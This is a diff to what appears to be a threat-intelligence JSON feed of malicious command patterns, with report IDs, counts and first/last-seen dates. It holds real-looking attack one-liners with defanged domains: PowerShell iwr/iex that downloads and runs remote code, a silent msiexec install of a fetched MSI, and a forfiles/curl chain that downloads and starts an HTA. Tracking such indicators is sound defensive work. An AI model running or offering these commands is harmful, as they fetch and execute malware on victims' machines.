@@ -862,6 +862,21 @@
     ]
   },
   {
+    "Pattern": "iwr <URL> -UseBasicParsing | Out-Null;iex(irm <URL>);exit",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 3,
+    "FirstSeen": "2026-12-12T09:53:37.989000+00:00",
+    "LastSeen": "2026-12-13T07:16:54.169000+00:00",
+    "ReportIds": [
+      "cmxk8m35c079g0oml37l900v8",
+      "cmxkjtmiv07c70omlzt30433v",
+      "cmxligdsb07sv0omlxvic1cs7"
+    ],
+    "PayloadExamples": [
+      "iwr https://ballardinteractive[.]com/OT -UseBasicParsing | Out-Null;iex(irm nersdeoyioyrpr[.]com/h);exit"
+    ]
+  },
+  {
     "Pattern": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"<URL>\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
     "DistinctPayloadCount": 1,
     "ReportCount": 2,
@@ -901,20 +916,6 @@
     ],
     "PayloadExamples": [
       "forfiles /m explorer.exe /p %SystemRoot% /c \"cmd /c pushd %TEMP% && curl --silent --output pleiscour.hta https://gitlab[.]com/api/v4/projects/89934537/repository/files/pleiscour.yhm/raw?ref=main && start pleiscour.hta\""
-    ]
-  },
-  {
-    "Pattern": "iwr <URL> -UseBasicParsing | Out-Null;iex(irm <URL>);exit",
-    "DistinctPayloadCount": 1,
-    "ReportCount": 2,
-    "FirstSeen": "2026-12-12T09:53:37.989000+00:00",
-    "LastSeen": "2026-12-12T15:07:25.458000+00:00",
-    "ReportIds": [
-      "cmxk8m35c079g0oml37l900v8",
-      "cmxkjtmiv07c70omlzt30433v"
-    ],
-    "PayloadExamples": [
-      "iwr https://ballardinteractive[.]com/OT -UseBasicParsing | Out-Null;iex(irm nersdeoyioyrpr[.]com/h);exit"
     ]
   },
   {
